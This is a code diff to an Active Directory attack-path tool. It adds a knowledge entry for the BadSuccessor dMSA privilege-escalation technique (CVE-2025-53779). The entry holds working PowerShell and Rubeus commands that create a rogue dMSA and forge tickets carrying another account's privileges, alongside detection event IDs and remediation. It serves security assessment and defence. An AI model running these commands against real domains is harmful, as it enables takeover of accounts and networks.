@@ -387,6 +387,24 @@ export const EDGE_INTEL = {
     references: ["BloodHound CE Edge: ReadGMSAPassword"]
   },
 
+  BadSuccessor: {
+    category: "Privilege Escalation",
+    mitre: "T1098 / T1558 (dMSA Migration Abuse, BadSuccessor)",
+    summary: "From a principal: it can create a delegated managed service account (dMSA) in an OU, or rewrite an existing dMSA, while a Windows Server 2025 DC is not confirmed patched for CVE-2025-53779 and a KDS root key exists, so the dMSA can inherit any account's privileges. From a dMSA: its msDS-ManagedAccountPrecededByLink names this account and the link is honoured, so the dMSA's tickets carry this account's privileges.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# impacket 0.13+ ships examples/badsuccessor.py; check its --help for the exact flags\n` +
+      `# 1. as ${srcSam}@${dom}, create a dMSA in the writable OU on ${dc}\n` +
+      `# 2. set msDS-ManagedAccountPrecededByLink=<target DN> and msDS-DelegatedMSAState=2\n` +
+      `# 3. request a service ticket for the dMSA; its PAC carries the target's groups`,
+    windowsAbuse: ({ dom }) =>
+      `New-ADServiceAccount -Name kad_dmsa -DNSHostName kad_dmsa.${dom} -CreateDelegatedServiceAccount -Path '<OU DN>'\n` +
+      `Set-ADServiceAccount kad_dmsa -Replace @{'msDS-ManagedAccountPrecededByLink'='<target DN>';'msDS-DelegatedMSAState'=2}\n` +
+      `Rubeus.exe asktgs /targetuser:kad_dmsa$ /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<TGT>`,
+    opsec: "dMSA creation (Event ID 5137) and attribute changes (Event ID 5136 on msDS-ManagedAccountPrecededByLink / msDS-DelegatedMSAState), then a TGS for the dMSA (Event ID 4769).",
+    remediation: "Patch every Windows Server 2025 DC (CVE-2025-53779), remove CreateChild/control rights on OUs from non-Tier-0 principals, and delete rogue dMSAs.",
+    references: ["Akamai: BadSuccessor (2025)", "Akamai: BadSuccessor patch analysis (CVE-2025-53779)", "SpecterOps: Understanding and mitigating BadSuccessor"]
+  },
+
   ReadLAPSPassword: {
     category: "Credential Access",
     mitre: "T1555 (LAPS Cleartext Password Read)",
